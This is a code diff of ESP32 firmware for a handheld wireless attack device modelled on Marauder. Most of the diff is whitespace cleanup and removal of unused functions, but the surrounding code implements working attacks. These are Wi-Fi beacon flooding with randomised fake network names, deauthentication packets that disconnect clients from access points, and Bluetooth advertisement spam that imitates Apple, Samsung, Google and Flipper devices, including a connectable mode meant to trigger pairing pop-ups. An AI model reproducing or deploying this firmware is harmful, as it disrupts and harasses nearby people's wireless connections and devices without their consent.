@@ -70,16 +70,13 @@ const char** subItems = nullptr;
 int subCount = 0;
 int subSel = 0;
 int subValues[8] = {0};       // значения настраиваемых пунктов (канал, count...)
-const char* subValueLabels[8] = {nullptr};  // если != nullptr — пункт принимает значение
 
 // === Beacon settings ===
 char beaconSSID[33] = "MARADER-GUEST";
-int  beaconChannel = 6;
 // Количество фейковых точек: кратно 5, минимум 5, максимум 40
 // (шаг 5: 5,10,15,20,25,30,35,40)
 #define BEACON_MIN   5
 #define BEACON_MAX   40
-#define BEACON_STEP  5
 int  beaconCount = 10;
 int  beaconInterval = 5;      // задержка между beacon'ами (мс)
 int  beaconPower = 85;        // TX power (dBm, 0-85)
@@ -168,7 +165,7 @@ String generateRandomSSID() {
   randomSeed(esp_random());  // hardware RNG
   int type = random(3);
   String ssid;
-  
+
   if (type == 0) {
     // PREFIX + SUFFIX
     ssid = String(SSID_PREFIX[random(16)]) + SSID_SUFFIX[random(14)];
@@ -179,7 +176,7 @@ String generateRandomSSID() {
     // PREFIX + tech + number
     ssid = String(SSID_PREFIX[random(16)]) + SSID_TECH[random(13)] + String(random(10, 99));
   }
-  
+
   return ssid;
 }
 
@@ -250,7 +247,7 @@ void loop() {
   // --- Dispatch ---
   switch (curScreen) {
     case SCR_MENU:        handleMenuNav(); break;
-    case SCR_WIFI_SCAN:   
+    case SCR_WIFI_SCAN:
       if (scanInProgress) handleWifiScan();
       else handleWifiNav();  // навигация по результатам
       break;
@@ -360,11 +357,11 @@ void handleBLEMenuNav() {
     // BLE menu has 2 items: Scan, Spam
     static int bleMenuIdx = 0;
     bleMenuIdx = constrain(bleMenuIdx + delta, 0, 1);
-    
+
     static const char* bleItems[] = {"BLE Scan", "BLE Spam"};
     static const char* hint = "OK=sel  BACK";
     drawList("BLE", bleItems, 2, bleMenuIdx, hint, 0);
-    
+
     // Сохраняем для onSelect
     static int* ptr = &bleMenuIdx;
     // HACK: используем глобальную переменную для передачи в onSelect
@@ -382,7 +379,7 @@ void handleBLESpamMenuNav() {
     int delta = encStep - lastStep;
     lastStep = encStep;
     bleSpamType = constrain(bleSpamType + delta, 0, 6);
-    
+
     static const char* spamItems[] = {"Apple", "Samsung", "Google", "Flipper", "BT Names", "All", "GATT Pair"};
     static const char* hint = "OK=start  BACK";
     drawList("BLE Spam Type", spamItems, 7, bleSpamType, hint, 0);
@@ -594,33 +591,24 @@ void openBeaconMenu() {
 // BLE инициализация
 void startBLE() {
   if (bleInitialized) return;
-  
+
   // Останавливаем WiFi перед инициализацией BLE
   WiFi.mode(WIFI_OFF);
   delay(100);
-  
+
   bool initResult = NimBLEDevice::init("");
-  
+
   if (initResult) {
     bleInitialized = true;
   } else {
   }
 }
 
-void stopBLE() {
-  if (!bleInitialized) return;
-  NimBLEDevice::deinit(true);
-  bleInitialized = false;
-  pBLEScan = nullptr;
-  pBLEServer = nullptr;
-  pBLEAdv = nullptr;
-}
-
 // BLE Scan callback
 class BLEScanCallbacks : public NimBLEScanCallbacks {
   void onResult(const NimBLEAdvertisedDevice* advertisedDevice) override {
     if (bleDeviceCount >= BLE_MAX_DEVICES) return;
-    
+
     // Дедупликация по MAC
     String macStr = advertisedDevice->getAddress().toString().c_str();
     for (int i = 0; i < bleDeviceCount; i++) {
@@ -631,7 +619,7 @@ class BLEScanCallbacks : public NimBLEScanCallbacks {
         return;
       }
     }
-    
+
     // Новое устройство
     MARADERBLEDevice& dev = bleDevices[bleDeviceCount];
     strncpy(dev.mac, macStr.c_str(), sizeof(dev.mac) - 1);
@@ -639,15 +627,15 @@ class BLEScanCallbacks : public NimBLEScanCallbacks {
     dev.rssi = advertisedDevice->getRSSI();
     dev.lastSeen = millis();
     dev.valid = true;
-    
+
     // Копируем payload
     const std::vector<uint8_t>& payload = advertisedDevice->getPayload();
     dev.payloadSize = min((size_t)sizeof(dev.payload), payload.size());
     memcpy(dev.payload, payload.data(), dev.payloadSize);
-    
+
     bleDeviceCount++;
   }
-  
+
   void onScanEnd(const NimBLEScanResults& results, int reason) override {
     bleScanActive = false;
     drawBLEList();
@@ -674,7 +662,7 @@ static MARADERServerCallbacks bleServerCB;
 
 void startBLEScan() {
   startBLE();
-  
+
   if (!pBLEScan) {
     pBLEScan = NimBLEDevice::getScan();
     pBLEScan->setScanCallbacks(&bleScanCB, false);
@@ -682,15 +670,15 @@ void startBLEScan() {
     pBLEScan->setInterval(100);
     pBLEScan->setWindow(99);
   }
-  
+
   bleDeviceCount = 0;
   bleSelectedDevice = 0;
   bleDeviceScroll = 0;
   bleScanActive = true;
-  
+
   curScreen = SCR_BLE_SCAN;
   drawBLEList();
-  
+
   // NimBLE 2.x: длительность в МИЛИСЕКУНДАХ (в 1.x были секунды)
   pBLEScan->start((uint32_t)bleScanDuration * 1000, false);
 }
@@ -698,7 +686,7 @@ void startBLEScan() {
 void drawBLEList() {
   spr.fillSprite(TFT_BLACK);
   spr.setTextColor(TFT_CYAN, TFT_BLACK);
-  
+
   if (bleScanActive) {
     spr.drawString("BLE Scan...", 2, 2, 1);
     spr.setTextColor(TFT_WHITE, TFT_BLACK);
@@ -709,26 +697,26 @@ void drawBLEList() {
     spr.drawString("No devices found", 4, 20, 1);
   } else {
     spr.drawString("BLE Devices", 2, 2, 1);
-    
+
     const int TOP = 14, STEP = 10, VISIBLE = 6;
     for (int i = 0; i < VISIBLE; i++) {
       int idx = bleDeviceScroll + i;
       if (idx >= bleDeviceCount) break;
       int y = TOP + i * STEP;
-      
+
       if (idx == bleSelectedDevice) {
         spr.fillRect(0, y - 1, 160, 10, TFT_WHITE);
         spr.setTextColor(TFT_BLACK, TFT_WHITE);
       } else {
         spr.setTextColor(TFT_WHITE, TFT_BLACK);
       }
-      
+
       // Формат: "MAC  RSSI"
       char line[32];
       snprintf(line, sizeof(line), "%s %d", bleDevices[idx].mac, bleDevices[idx].rssi);
       spr.drawString(line, 4, y, 1);
     }
-    
+
     // Индикатор прокрутки
     if (bleDeviceCount > VISIBLE) {
       spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
@@ -737,7 +725,7 @@ void drawBLEList() {
       spr.drawString(info, 128, 2, 1);
     }
   }
-  
+
   spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
   spr.drawString("OK=spam BACK", 4, 72, 1);
   spr.pushSprite(0, 0);
@@ -745,13 +733,13 @@ void drawBLEList() {
 
 void handleBLEScanNav() {
   if (bleScanActive || bleDeviceCount == 0) return;
-  
+
   static int lastStep = 0;
   if (encStep != lastStep) {
     int delta = encStep - lastStep;
     lastStep = encStep;
     bleSelectedDevice = constrain(bleSelectedDevice + delta, 0, bleDeviceCount - 1);
-    
+
     // Прокрутка
     const int VISIBLE = 6;
     if (bleSelectedDevice >= bleDeviceScroll + VISIBLE) {
@@ -759,7 +747,7 @@ void handleBLEScanNav() {
     } else if (bleSelectedDevice < bleDeviceScroll) {
       bleDeviceScroll = bleSelectedDevice;
     }
-    
+
     drawBLEList();
   }
 }
@@ -769,7 +757,7 @@ NimBLEAdvertisementData getBLEPayload(int type) {
   NimBLEAdvertisementData advData;
   uint8_t raw[64];
   int i = 0;
-  
+
   switch (type) {
     case 0: { // Apple
       if (random(10) > 0) {
@@ -816,7 +804,7 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       }
       break;
     }
-    
+
     case 1: { // Samsung (15 байт)
       const uint8_t models[] = {0x1A, 0x02, 0x03, 0x06, 0x07, 0x08, 0x09, 0x0B, 0x0C, 0x11, 0x12, 0x14, 0x15, 0x16, 0x17, 0x1B, 0x1C, 0x1D, 0x1E, 0x20};
       raw[i++] = 0x0E;
@@ -836,7 +824,7 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       advData.addData(raw, i);
       break;
     }
-    
+
     case 2: { // Google Fast Pair (14 байт)
       raw[i++] = 0x03;
       raw[i++] = 0x03;
@@ -855,7 +843,7 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       advData.addData(raw, i);
       break;
     }
-    
+
     case 3: { // Flipper Zero (31 байт) — точная копия эталона Marauder
       char Name[6];
       const char letters[] = "ABCDEFGHIJKLMNOPQRSTUVWXYZ";
@@ -888,7 +876,7 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       advData.addData(raw, i);
       break;
     }
-    
+
     case 4: { // BT Names — виден в системном списке Bluetooth на любом Android
       // Flags + Complete Local Name + TX Power (правдоподобное устройство)
       const char* names[] = {"Mi True Wireless", "Redmi Buds 4", "Mi Band 7",
@@ -898,7 +886,7 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       int nameCount = sizeof(names) / sizeof(names[0]);
       const char* name = names[random(nameCount)];
       int nameLen = strlen(name);
-      
+
       // AD Structure 1: Flags (LE General Discoverable + BR/EDR Not Supported)
       raw[i++] = 0x02;
       raw[i++] = 0x01;
@@ -915,7 +903,7 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       advData.addData(raw, i);
       break;
     }
-    
+
     case 5: { // All — случайный тип (0..4)
       int t = random(5);
       NimBLEAdvertisementData sub = getBLEPayload(t);
@@ -936,26 +924,26 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       const char* services[] = {"0000ffe0", "00001101", "00001812", "0000180d", "0000180f"};
       const char* names[] = {"Mi Band 7", "HC-05", "Bluetooth Keyboard", "Heart Rate Monitor", "BT Battery"};
       int svcIdx = random(5);
-      
+
       // Flags: LE General Discoverable + BR/EDR Not Supported
       raw[i++] = 0x02;
       raw[i++] = 0x01;
       raw[i++] = 0x06;
-      
+
       // Complete Local Name
       int nameLen = strlen(names[svcIdx]);
       raw[i++] = (uint8_t)(nameLen + 1);
       raw[i++] = 0x09;
       memcpy(&raw[i], names[svcIdx], nameLen);
       i += nameLen;
-      
+
       // TX Power Level
       raw[i++] = 0x02;
       raw[i++] = 0x0A;
       raw[i++] = (uint8_t)(random(20) - 10);  // -10..+10 dBm
-      
+
       advData.addData(raw, i);
-      
+
       // Добавляем Service UUID в scan response (через separate scan data)
       // В NimBLE 2.x это делается через pBLEAdv->setScanResponseData()
       // Но для простоты пока добавляем в основной adv data как 16-bit UUID
@@ -963,14 +951,14 @@ NimBLEAdvertisementData getBLEPayload(int type) {
       break;
     }
   }
-  
+
   return advData;
 }
 
 void startBLESpam(int type) {
   bleSpamType = type;
   startBLE();
-  
+
   // Генерируем случайный MAC и устанавливаем его (как в Marauder)
   uint8_t mac[6];
   for (int i = 0; i < 6; i++) {
@@ -978,10 +966,10 @@ void startBLESpam(int type) {
   }
   // Устанавливаем старший бит для random static address (требование BLE спецификации)
   mac[5] |= 0xC0;
-  
+
   NimBLEDevice::setOwnAddrType(BLE_OWN_ADDR_RANDOM);
   NimBLEDevice::setOwnAddr(mac);
-  
+
   if (!pBLEServer) {
     pBLEServer = NimBLEDevice::createServer();
     pBLEAdv = pBLEServer->getAdvertising();
@@ -990,10 +978,10 @@ void startBLESpam(int type) {
       pBLEServer->setCallbacks(&bleServerCB, false);
     }
   }
-  
+
   NimBLEAdvertisementData advData = getBLEPayload(type);
   pBLEAdv->setAdvertisementData(advData);
-  
+
   // GATT Pair режим: connectable advertising + scan response с Service UUID
   // Это ключевое отличие от пассивного спама: телефон может подключиться,
   // Android покажет pairing popup для известных типов устройств (HR, HID и т.п.)
@@ -1021,12 +1009,12 @@ void startBLESpam(int type) {
     pBLEAdv->setMinInterval(0x20);
     pBLEAdv->setMaxInterval(0x20);
   }
-  
+
   bleSpamRunning = true;
   bleSpamLastPacket = 0;
   bleSpamPacketCount = 0;
   bleConnectCount = 0;  // сброс счётчика подключений
-  
+
   curScreen = SCR_BLE_SPAM_RUN;
   spr.fillSprite(TFT_BLACK);
   spr.setTextColor(TFT_CYAN, TFT_BLACK);
@@ -1035,7 +1023,7 @@ void startBLESpam(int type) {
   spr.drawString("Sending...", 4, 20, 1);
   spr.drawString("HOLD=stop", 4, 72, 1);
   spr.pushSprite(0, 0);
-  
+
   pBLEAdv->start();
 }
 
@@ -1049,10 +1037,10 @@ void stopBLESpam() {
 
 void tickBLESpam() {
   if (!bleSpamRunning) return;
-  
+
   if (millis() - bleSpamLastPacket < bleSpamInterval) return;
   bleSpamLastPacket = millis();
-  
+
   // GATT Pair режим: connectable advertising живой постоянно,
   // НЕ перезапускаем его (перезапуск сбрасывает connection-состояние).
   // Только обновляем счётчик для экрана.
@@ -1065,7 +1053,7 @@ void tickBLESpam() {
     pBLEAdv->start();
     bleSpamPacketCount++;
   }
-  
+
   // Обновляем экран раз в 500 мс
   static unsigned long lastDraw = 0;
   if (millis() - lastDraw > 500) {
@@ -1100,11 +1088,6 @@ void openApMenu() {
 
 // === Редактирование значений: энкодер меняет, OK подтверждает ===
 // Минимальная настройка: канал 1-13, count 5-40 (кратно 5), SSID/pass — цикл пресетов
-void editBeaconChannel() {
-  // Циклическая смена канала энкодером прямо тут — упрощённо: OK циклится
-  beaconChannel = (beaconChannel % 13) + 1;
-  drawSub();
-}
 void editBeaconCount() {
   // Цикл: 5, 10, 15, 20, 25, 30, 35, 40 (кратно 5, min 5, max 40)
   int options[] = {5, 10, 15, 20, 25, 30, 35, 40};
@@ -1121,15 +1104,6 @@ void editBeaconCount() {
   beaconCount = options[optIdx];
   drawSub();
 }
-void editBeaconSSID() {
-  // Пресеты SSID (полноценный редактор символов — следующая итерация)
-  const char* presets[] = {"MARADER-GUEST", "FREE-WIFI", "Click to Join", "TotalWiFi", "xfinitywifi"};
-  static int pIdx = 0;
-  pIdx = (pIdx + 1) % 5;
-  strncpy(beaconSSID, presets[pIdx], 33);
-  drawSub();
-}
-
 // === Интервал между beacon'ами ===
 void editBeaconInterval() {
   // Цикл: 1, 5, 10, 50, 100 мс
@@ -1172,7 +1146,7 @@ void showApIP() {
   spr.setTextColor(TFT_CYAN, TFT_BLACK);
   spr.drawString("AP Info", 2, 2, 1);
   spr.setTextColor(TFT_WHITE, TFT_BLACK);
-  
+
   if (apRunning) {
     spr.drawString("Status: RUNNING", 4, 20, 1);
     spr.drawString("SSID: ", 4, 32, 1);
@@ -1183,7 +1157,7 @@ void showApIP() {
     spr.drawString("Status: STOPPED", 4, 20, 1);
     spr.drawString("Start AP first", 4, 35, 1);
   }
-  
+
   spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
   spr.drawString("BACK", 130, 72, 1);
   spr.pushSprite(0, 0);
@@ -1195,7 +1169,7 @@ void showApIP() {
 void genApPassword() {
   String newPass = generateRandomPassword(10);
   newPass.toCharArray(apPass, sizeof(apPass));
-  
+
   spr.fillSprite(TFT_BLACK);
   spr.setTextColor(TFT_CYAN, TFT_BLACK);
   spr.drawString("Password Generated", 2, 2, 1);
@@ -1238,7 +1212,7 @@ void startBeaconSpam() {
 
   int targets = (beaconCount >= BEACON_MIN && beaconCount <= BEACON_MAX) ? beaconCount : BEACON_MAX;
   int sent = 0;
-  
+
   // Генерируем УНИКАЛЬНЫЕ случайные SSID из словаря (без дубликатов)
   String ssidList[40];   // максимум BEACON_MAX
   int uniqueCount = 0;
@@ -1256,24 +1230,24 @@ void startBeaconSpam() {
       }
       if (!dup) break;
     } while (attempts < 10);
-    
+
     ssidList[uniqueCount] = newSSID;
     uniqueCount++;
   }
   targets = uniqueCount;  // обновляем количество реальных точек
-  
+
   // Устанавливаем TX power
   esp_wifi_set_max_tx_power(beaconPower * 4);
-  
+
   // Спамим ЦИКЛИЧЕСКИ на каждом канале 1-13 (пока не нажмём BACK)
   unsigned long spamStart = millis();
   bool running = true;
-  
+
   while (running) {
     for (int ch = 1; ch <= 13 && running; ch++) {
       esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
       delay(5);
-      
+
       for (int i = 0; i < targets && running; i++) {
         char ssid[33];
         ssidList[i].toCharArray(ssid, 33);
@@ -1281,10 +1255,10 @@ void startBeaconSpam() {
         delay(beaconInterval);
       }
     }
-    
+
     // Проверяем, не нажал ли BACK (через флаг)
     if (millis() - spamStart > 30000) break;  // максимум 30 секунд
-    
+
     // Обновляем экран
     if (millis() % 500 < 100) {  // раз в полсекунды
       spr.setTextColor(TFT_GREEN, TFT_BLACK);
@@ -1293,7 +1267,7 @@ void startBeaconSpam() {
       spr.drawString(prog, 4, 56, 1);
       spr.pushSprite(0, 0);
     }
-    
+
     // Проверяем кнопку BACK
     bool btnNow = digitalRead(ENC_SW);
     if (btnNow == LOW && millis() - btnDownAt > 700) {
@@ -1319,14 +1293,14 @@ bool sendBeacon(const char* ssid, uint8_t channel) {
   // Frame Control: Type=0 (Management), Subtype=8 (Beacon), Flags=0
   frame[idx++] = 0x80;  // Protocol version + Type
   frame[idx++] = 0x00;  // Flags
-  
+
   // Duration: 0x0000 (для beacon в infrastructure mode)
   frame[idx++] = 0x00; frame[idx++] = 0x00;
-  
+
   // Addr1 (Destination): BROADCAST ff:ff:ff:ff:ff:ff
   uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
   memcpy(&frame[idx], broadcast, 6); idx += 6;
-  
+
   // Addr2 (BSSID / Source): рандомный локальный адрес
   uint8_t bssid[6];
   bssid[0] = 0x02;  // locally administered, unicast
@@ -1336,10 +1310,10 @@ bool sendBeacon(const char* ssid, uint8_t channel) {
   bssid[4] = random(256);
   bssid[5] = random(256);
   memcpy(&frame[idx], bssid, 6); idx += 6;
-  
+
   // Addr3 (BSSID): тот же что Addr2
   memcpy(&frame[idx], bssid, 6); idx += 6;
-  
+
   // Sequence Control: fragment=0, sequence=0 (driver перезапишет если en_sys_seq=true)
   frame[idx++] = 0x00; frame[idx++] = 0x00;
 
@@ -1351,16 +1325,16 @@ bool sendBeacon(const char* ssid, uint8_t channel) {
   frame[idx++] = (ts >> 16) & 0xFF;
   frame[idx++] = (ts >> 24) & 0xFF;
   frame[idx++] = 0x00; frame[idx++] = 0x00; frame[idx++] = 0x00; frame[idx++] = 0x00;
-  
+
   // Beacon Interval: 0x0064 (100 TU = ~102.4 ms)
   frame[idx++] = 0x64; frame[idx++] = 0x00;
-  
+
   // Capability Information: ESS + Short Preamble
   // bit 0: ESS=1, bit 1: Short Preamble=1 -> 0x0011 (little endian: 0x11 0x00)
   frame[idx++] = 0x11; frame[idx++] = 0x00;
 
   // === Information Elements ===
-  
+
   // SSID Parameter Set (IE id=0)
   int ssidLen = strlen(ssid);
   if (ssidLen > 32) ssidLen = 32;
@@ -1376,10 +1350,10 @@ bool sendBeacon(const char* ssid, uint8_t channel) {
   // === Отправка ===
   // en_sys_seq=true: драйвер сам проставит sequence number (требование после WiFi start)
   esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, frame, idx, true);
-  
+
   if (err != ESP_OK) {
   }
-  
+
   return err == ESP_OK;
 }
 
@@ -1501,10 +1475,10 @@ void sendDeauthPacket(const uint8_t* targetMac, const uint8_t* apBssid, uint8_t 
   // Marauder использует WIFI_IF_AP, не WIFI_IF_STA!
   // Отправляет 6 пакетов: 3 AP→STA + 3 STA→AP
   // en_sys_seq=false — свой sequence (в AP-режиме работает)
-  
+
   uint8_t frame[26];
   memcpy(frame, DEAUTH_TPL, sizeof frame);
-  
+
   // === Пакет 1-3: AP→STA (deauth от точки к клиенту) ===
   frame[4] = targetMac[0]; frame[5] = targetMac[1]; frame[6] = targetMac[2];
   frame[7] = targetMac[3]; frame[8] = targetMac[4]; frame[9] = targetMac[5];
@@ -1512,11 +1486,11 @@ void sendDeauthPacket(const uint8_t* targetMac, const uint8_t* apBssid, uint8_t 
   frame[13] = apBssid[3]; frame[14] = apBssid[4]; frame[15] = apBssid[5];
   frame[16] = apBssid[0]; frame[17] = apBssid[1]; frame[18] = apBssid[2];
   frame[19] = apBssid[3]; frame[20] = apBssid[4]; frame[21] = apBssid[5];
-  
+
   // Marauder: changeChannel перед каждой отправкой
   esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
   delay(1);
-  
+
   for (int i = 0; i < 3; i++) {
     esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
     if (err != ESP_OK) {
@@ -1530,7 +1504,7 @@ void sendDeauthPacket(const uint8_t* targetMac, const uint8_t* apBssid, uint8_t 
       deauthLastErr = 0;
     }
   }
-  
+
   // === Пакет 4-6: STA→AP (deauth от клиента к точке) ===
   frame[4] = apBssid[0]; frame[5] = apBssid[1]; frame[6] = apBssid[2];
   frame[7] = apBssid[3]; frame[8] = apBssid[4]; frame[9] = apBssid[5];
@@ -1538,7 +1512,7 @@ void sendDeauthPacket(const uint8_t* targetMac, const uint8_t* apBssid, uint8_t 
   frame[13] = targetMac[3]; frame[14] = targetMac[4]; frame[15] = targetMac[5];
   frame[16] = targetMac[0]; frame[17] = targetMac[1]; frame[18] = targetMac[2];
   frame[19] = targetMac[3]; frame[20] = targetMac[4]; frame[21] = targetMac[5];
-  
+
   for (int i = 0; i < 3; i++) {
     esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
     if (err != ESP_OK) {
@@ -1700,7 +1674,7 @@ void stopDeauth() {
   if (!deauthRunning) return;
   deauthRunning = false;
   deauthCurrentTarget = -1;
-  
+
   // Возвращаем WiFi в исходное состояние (как было до атаки)
   esp_wifi_stop();
   delay(50);
@@ -1800,7 +1774,7 @@ void drawStationList() {
     int idx = deauthStationScroll + i;
     if (idx >= totalItems) break;
     int y = TOP + i * STEP;
-    
+
     // Последняя позиция = "Broadcast All"
     if (idx >= deauthStationCount) {
       if (idx == deauthSelectedStation) {
@@ -1954,7 +1928,7 @@ void drawWifiResults() {
   if (apCount == 0) { showNoNetworks(); return; }
 
   const int TOP = 14, STEP = 9, VISIBLE = 6;
-  
+
   // Прокрутка: если выбранная сеть perto к концу, сдвигаем
   if (wifiSelected >= VISIBLE) {
     wifiScrollOffset = wifiSelected - VISIBLE + 1;
@@ -1966,7 +1940,7 @@ void drawWifiResults() {
     int idx = wifiScrollOffset + i;
     if (idx >= apCount) break;
     int y = TOP + i * STEP;
-    
+
     if (idx == wifiSelected) {
       spr.fillRect(0, y - 1, 160, 10, TFT_WHITE);
       spr.setTextColor(TFT_BLACK, TFT_WHITE);
@@ -1996,7 +1970,7 @@ void drawWifiResults() {
     sprintf(info, "%d/%d", wifiSelected + 1, apCount);
     spr.drawString(info, 128, 2, 1);
   }
-  
+
   spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
   spr.drawString("ENC=scroll BACK", 4, 72, 1);
   spr.pushSprite(0, 0);
